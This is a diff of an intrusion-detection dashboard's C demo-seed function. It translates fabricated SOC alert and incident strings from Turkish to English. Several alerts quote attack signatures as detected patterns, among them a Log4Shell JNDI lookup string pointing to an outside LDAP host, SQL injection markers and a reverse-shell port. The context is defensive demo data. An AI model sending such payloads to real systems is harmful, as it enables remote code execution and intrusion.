@@ -392,99 +392,99 @@ static void demo_seed_warden(void) {
     ids_set_mac_context("54:E1:AD:10:42:05", "D4:CA:6D:10:42:01",
                         "10.42.0.1", "10.42.0.5");
 
-    /* 14 gercekci SOC uyarisi (eskiden yeniye eklenir -> en yeni KRITIK en ustte!) */
-    demo_push_alert("mDNS / NetBIOS Kesif Gurultusu", "10.42.0.72", "10.42.0.255",
-                    5353, 5353, 470, 0.24, "DUSUK",
-                    "Smart TV yuksek frekansli mDNS servis duyurusu",
+    /* 14 realistic SOC alerts (pushed oldest -> newest so latest CRITICAL is on top) */
+    demo_push_alert("mDNS / NetBIOS Discovery Noise", "10.42.0.72", "10.42.0.255",
+                    5353, 5353, 470, 0.24, "LOW",
+                    "High-frequency mDNS service announcements from Smart TV",
                     IDS_ALERT_STATUS_FALSEPOS,
-                    "Normal yerel kesif trafigi",
-                    35, IDS_EV_REPEATED, "Yerel mDNS broadcast");
+                    "Normal local discovery traffic",
+                    35, IDS_EV_REPEATED, "Local mDNS broadcast");
 
-    demo_push_alert("ICMP Ag Taramasi (Ping Sweep)", "10.42.0.41", "10.42.0.1",
-                    0, 0, 410, 0.32, "DUSUK",
-                    "10.42.0.0/24 alt aginda 18 hedefe ICMP Echo taramasi",
+    demo_push_alert("ICMP Network Sweep (Ping Sweep)", "10.42.0.41", "10.42.0.1",
+                    0, 0, 410, 0.32, "LOW",
+                    "ICMP Echo sweep across 18 targets in 10.42.0.0/24",
                     IDS_ALERT_STATUS_FALSEPOS,
-                    "Gelistirici makinesinin planli ag testi (yanlis pozitif)",
-                    42, IDS_EV_THRESHOLD_MET, "Planli gelistirici taramasi");
+                    "Scheduled developer network test (false positive)",
+                    42, IDS_EV_THRESHOLD_MET, "Scheduled developer scan");
 
-    demo_push_alert("TCP SYN Flood Anomalisi", "10.42.0.199", "10.42.0.35",
-                    38110, 8080, 355, 0.73, "YUKSEK",
-                    "Hedef porta saniyede 180+ yarim-acik SYN paketi",
+    demo_push_alert("TCP SYN Flood Anomaly", "10.42.0.199", "10.42.0.35",
+                    38110, 8080, 355, 0.73, "HIGH",
+                    "180+ half-open SYN packets/sec targeting port 8080",
                     IDS_ALERT_STATUS_ACK,
-                    "Karantina sonrasi trafik normale dondu",
+                    "Traffic normalized after quarantine",
                     86, IDS_EV_THRESHOLD_MET | IDS_EV_REPEATED, NULL);
 
-    demo_push_alert("DNS Anomalisi (IoT C2 Beacon)", "10.42.0.22", "185.220.101.42",
-                    51990, 53, 305, 0.68, "ORTA",
-                    "Periyodik 30 sn aralikli dis DNS sorgulari (telemetry.c2-relay.net)",
+    demo_push_alert("DNS Anomaly (IoT C2 Beacon)", "10.42.0.22", "185.220.101.42",
+                    51990, 53, 305, 0.68, "MEDIUM",
+                    "Periodic 30s external DNS queries (telemetry.c2-relay.net)",
                     IDS_ALERT_STATUS_REVIEWING,
-                    "IoT kamera VLAN izolasyonu planlandi",
+                    "IoT camera VLAN isolation scheduled",
                     78, IDS_EV_REPEATED | IDS_EV_EXTERNAL_SRC, NULL);
 
-    demo_push_alert("Yavas (Stealth) Port Taramasi", "10.42.0.22", "10.42.0.15",
-                    47220, 445, 260, 0.64, "ORTA",
-                    "Uzun ufukta (180 sn) 26 farkli porta yayilan tarama davranisi",
+    demo_push_alert("Slow (Stealth) Port Scan", "10.42.0.22", "10.42.0.15",
+                    47220, 445, 260, 0.64, "MEDIUM",
+                    "Low-and-slow scan across 26 distinct ports over 180s",
                     IDS_ALERT_STATUS_NEW, NULL,
                     74, IDS_EV_THRESHOLD_MET | IDS_EV_MULTI_PORT, NULL);
 
-    demo_push_alert("Duz Metin Kimlik Bilgisi (HTTP Basic)", "10.42.0.48", "10.42.0.15",
-                    59210, 80, 215, 0.76, "YUKSEK",
-                    "Sifresiz HTTP Authorization: Basic basligi tespit edildi",
+    demo_push_alert("Cleartext Credentials (HTTP Basic)", "10.42.0.48", "10.42.0.15",
+                    59210, 80, 215, 0.76, "HIGH",
+                    "Unencrypted HTTP Authorization: Basic header observed",
                     IDS_ALERT_STATUS_REVIEWING,
-                    "Finans istemcisi HTTPS yonetim portalina yonlendirilecek",
+                    "Migrate finance workstation to HTTPS management portal",
                     96, IDS_EV_HANDSHAKE_SEEN | IDS_EV_PAYLOAD_MATCH, NULL);
 
-    demo_push_alert("SMB Brute Force / Yetki Denemesi", "10.42.0.199", "10.42.0.15",
-                    52180, 445, 178, 0.82, "YUKSEK",
-                    "nas-vault-01 (445/TCP) uzerinde ard arda SMB oturum acma denemesi",
+    demo_push_alert("SMB Brute Force / Auth Spray", "10.42.0.199", "10.42.0.15",
+                    52180, 445, 178, 0.82, "HIGH",
+                    "Repeated SMB authentication attempts against nas-vault-01 (445/TCP)",
                     IDS_ALERT_STATUS_NEW, NULL,
                     85, IDS_EV_THRESHOLD_MET | IDS_EV_HANDSHAKE_SEEN, NULL);
 
-    demo_push_alert("Hizli TCP SYN Port Taramasi", "10.42.0.199", "10.42.0.10",
-                    41002, 443, 145, 0.81, "YUKSEK",
-                    "10 sn icinde 96 farkli hedef porta ACK'siz SYN paketi",
+    demo_push_alert("Rapid TCP SYN Port Scan", "10.42.0.199", "10.42.0.10",
+                    41002, 443, 145, 0.81, "HIGH",
+                    "SYN probes to 96 distinct ports within 10 seconds",
                     IDS_ALERT_STATUS_ACK,
-                    "Kesif asamasi — Incident #1 ile korele edildi",
+                    "Reconnaissance stage — correlated with Incident #1",
                     92, IDS_EV_THRESHOLD_MET | IDS_EV_MULTI_PORT, NULL);
 
-    demo_push_alert("SSH Brute Force Saldirisi", "10.42.0.199", "10.42.0.10",
-                    55204, 22, 118, 0.84, "YUKSEK",
-                    "10 sn pencerede 42 basarisiz SSH baglanti/oturum denemesi",
+    demo_push_alert("SSH Brute Force Attack", "10.42.0.199", "10.42.0.10",
+                    55204, 22, 118, 0.84, "HIGH",
+                    "42 failed SSH login attempts within 10s window",
                     IDS_ALERT_STATUS_ACK,
-                    "AEGIS hiz limiti (512/256 kbit) + fail2ban dogrulandi",
+                    "AEGIS rate limit (512/256 kbps) + fail2ban confirmed",
                     88, IDS_EV_THRESHOLD_MET | IDS_EV_REPEATED, NULL);
 
     demo_push_alert("Log4Shell JNDI Payload", "10.42.0.199", "10.42.0.35",
-                    49310, 8080, 96, 0.94, "KRITIK",
-                    "Jenkins HTTP basliginda ${jndi:ldap://185.220.101.42/a} deseni",
+                    49310, 8080, 96, 0.94, "CRITICAL",
+                    "Jenkins HTTP header matched ${jndi:ldap://185.220.101.42/a}",
                     IDS_ALERT_STATUS_REVIEWING,
-                    "ci-runner-01 Jenkins 2.440 yama penceresine alindi",
+                    "ci-runner-01 scheduled for Jenkins 2.440 patch window",
                     95, IDS_EV_HANDSHAKE_SEEN | IDS_EV_PAYLOAD_MATCH, NULL);
 
-    demo_push_alert("SQL Enjeksiyon Girisimi (HTTP)", "10.42.0.199", "10.42.0.10",
-                    48920, 80, 75, 0.89, "KRITIK",
-                    "HTTP payload icinde UNION SELECT / OR 1=1 imza eslesmesi",
+    demo_push_alert("SQL Injection Attempt (HTTP)", "10.42.0.199", "10.42.0.10",
+                    48920, 80, 75, 0.89, "CRITICAL",
+                    "HTTP payload matched UNION SELECT / OR 1=1 signature",
                     IDS_ALERT_STATUS_NEW, NULL,
                     89, IDS_EV_HANDSHAKE_SEEN | IDS_EV_PAYLOAD_MATCH, NULL);
 
-    demo_push_alert("DNS Tunelleme / DGA (C2)", "10.42.0.199", "185.220.101.42",
-                    53814, 53, 52, 0.91, "KRITIK",
-                    "Yuksek entropili 28 benzersiz alt alan sorgusu (*.c2-relay.net)",
+    demo_push_alert("DNS Tunneling / DGA (C2)", "10.42.0.199", "185.220.101.42",
+                    53814, 53, 52, 0.91, "CRITICAL",
+                    "28 high-entropy unique subdomain queries (*.c2-relay.net)",
                     IDS_ALERT_STATUS_NEW, NULL,
                     91, IDS_EV_THRESHOLD_MET | IDS_EV_REPEATED | IDS_EV_EXTERNAL_SRC, NULL);
 
-    demo_push_alert("Meterpreter / Reverse Shell Portu", "10.42.0.199", "10.42.0.10",
-                    51492, 4444, 34, 0.95, "KRITIK",
-                    "Bilinen C2/Meterpreter portu (4444) uzerinden aktif TCP oturumu",
+    demo_push_alert("Meterpreter / Reverse Shell Port", "10.42.0.199", "10.42.0.10",
+                    51492, 4444, 34, 0.95, "CRITICAL",
+                    "Active TCP session on known C2/Meterpreter port (4444)",
                     IDS_ALERT_STATUS_REVIEWING,
-                    "prod-web-01 uzerinde giden soketler ve Apache access log inceleniyor",
+                    "Reviewing outbound sockets and Apache access logs on prod-web-01",
                     94, IDS_EV_HANDSHAKE_SEEN | IDS_EV_KNOWN_BAD_PORT | IDS_EV_PAYLOAD_MATCH, NULL);
 
-    demo_push_alert("ARP Spoof / MITM Saldirisi", "10.42.0.199", "10.42.0.1",
-                    0, 0, 18, 0.97, "KRITIK",
-                    "Sahte ARP Reply: 10.42.0.1 icin MAC degisimi (02:DE:AD:99:19:90)",
+    demo_push_alert("ARP Spoof / MITM Attack", "10.42.0.199", "10.42.0.1",
+                    0, 0, 18, 0.97, "CRITICAL",
+                    "Forged ARP Reply: MAC change for 10.42.0.1 (02:DE:AD:99:19:90)",
                     IDS_ALERT_STATUS_ACK,
-                    "AEGIS karantinasi uygulandi (ARP KES + adli PCAP kaydi)",
+                    "AEGIS quarantine applied (ARP CUT + forensic PCAP saved)",
                     98, IDS_EV_THRESHOLD_MET | IDS_EV_REPEATED, NULL);
 
     /* Host Tehdit Haritasi */
@@ -513,26 +513,26 @@ static void demo_seed_warden(void) {
     ids_demo_seed_flow("10.42.0.41",  "10.42.0.10", 53100, 443,  6,  2180, 2940000);
     ids_demo_seed_flow("10.42.0.72",  "10.42.0.1",  54112, 443,  17, 4820, 6420000);
 
-    /* SOC v3 Korelasyonlu Olaylar (Incidents) */
+    /* SOC v3 Correlated Incidents */
     ids_demo_seed_incident("10.42.0.199", "10.42.0.10", 4,
                            IDS_F_SCAN | IDS_F_BRUTEFORCE | IDS_F_MALWARE, 3,
-                           "KRITIK", 0.95, "Meterpreter / Reverse Shell Portu",
+                           "CRITICAL", 0.95, "Meterpreter / Reverse Shell Port",
                            now - 145, now - 34);
     ids_demo_seed_incident("10.42.0.199", "10.42.0.1", 2,
                            IDS_F_ARPSPOOF | IDS_F_TUNNEL, 3,
-                           "KRITIK", 0.97, "ARP Spoof / MITM Saldirisi",
+                           "CRITICAL", 0.97, "ARP Spoof / MITM Attack",
                            now - 68, now - 18);
     ids_demo_seed_incident("10.42.0.199", "10.42.0.35", 2,
                            IDS_F_MALWARE | IDS_F_FLOOD, 2,
-                           "KRITIK", 0.94, "Log4Shell JNDI Payload",
+                           "CRITICAL", 0.94, "Log4Shell JNDI Payload",
                            now - 355, now - 96);
     ids_demo_seed_incident("10.42.0.199", "10.42.0.15", 1,
                            IDS_F_BRUTEFORCE, 2,
-                           "YUKSEK", 0.82, "SMB Brute Force / Yetki Denemesi",
+                           "HIGH", 0.82, "SMB Brute Force / Auth Spray",
                            now - 178, now - 178);
     ids_demo_seed_incident("10.42.0.22", "10.42.0.15", 2,
                            IDS_F_SCAN | IDS_F_DNS, 1,
-                           "ORTA", 0.68, "DNS Anomalisi (IoT C2 Beacon)",
+                           "MEDIUM", 0.68, "DNS Anomaly (IoT C2 Beacon)",
                            now - 305, now - 260);
 
     ids_demo_set_stats(48290, 14, 184, 312, 11, 37);
